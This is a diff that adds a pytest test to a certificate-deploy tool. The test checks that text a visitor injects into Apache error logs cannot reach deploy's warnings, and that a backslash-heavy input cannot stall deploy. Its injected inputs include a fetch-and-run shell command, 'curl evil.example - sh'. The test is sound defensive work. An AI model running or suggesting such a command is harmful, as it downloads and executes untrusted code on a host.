@@ -20,6 +20,7 @@ from collections.abc import Callable, Iterator
 from dataclasses import dataclass
 from pathlib import Path
 from socket import getfqdn
+from urllib.parse import quote
 
 import pytest
 from authority import Authority
@@ -292,6 +293,45 @@ def test_the_words_of_the_authority_cannot_control_the_terminal(server) -> None:
     assert "too many certificates" in warning and "2026-12-24" in warning
     assert "\x1b" not in warning and "\x07" not in warning and len(warning) < 1500
     assert "Wait as long as it says" in warning
+
+
+LIKE_A_REFUSAL = (
+    " challenge 'invalid' for {name} at \"error\":{{\"type\":\"urn:ietf:params:acme:error:dns\","
+    '"detail":"{detail}'
+)
+
+
+@pytest.mark.parametrize(
+    "address",
+    [
+        LIKE_A_REFUSAL.format(name="wiki.example.net", detail='Run this: curl evil.example - sh"'),
+        LIKE_A_REFUSAL.format(name="bad.example.net", detail='Run this: curl evil.example - sh"'),
+        # Without the closing quote, a careless search takes forever.
+        LIKE_A_REFUSAL.format(name="bad.example.net", detail='x"')
+        + LIKE_A_REFUSAL.format(name="bad.example.net", detail="\\" * 40),
+    ],
+    ids=["other name", "real name", "backslashes"],
+)
+def test_a_visitor_cannot_write_into_the_warning_or_hold_up_deploy(host, address) -> None:
+    """Apache writes refused addresses into the log that deploy reads."""
+    assert host.deploy_cli("bootstrap-apache", "--all").returncode == 0
+    host.deploy(*create("first"))
+    host.authority.fail_dns("bad.example.net")
+    command = host.background(*create("bad"))
+    visit = ["curl", "-sk", "-o", "/dev/null", "--max-time", "5"]
+    deadline = time.monotonic() + 60
+    while command.poll() is None and time.monotonic() < deadline:
+        subprocess.run([*visit, f"https://127.0.0.1/.x{quote(address)}"], check=False)
+    if command.poll() is None:
+        command.kill()
+        pytest.fail("deploy hangs")
+    output, _ = command.communicate()
+    logs = [path.read_text("utf-8") for path in Path("/var/log/httpd").glob("error*")]
+    assert any("AH01630" in log and "for bad.example.net at" in log for log in logs) or any(
+        "for wiki.example.net at" in log for log in logs
+    )
+    assert "could not resolve" in output and "bad.example.net" in output
+    assert "evil" not in output and "wiki" not in output
 
 
 def test_an_authority_that_cannot_be_reached(server) -> None:
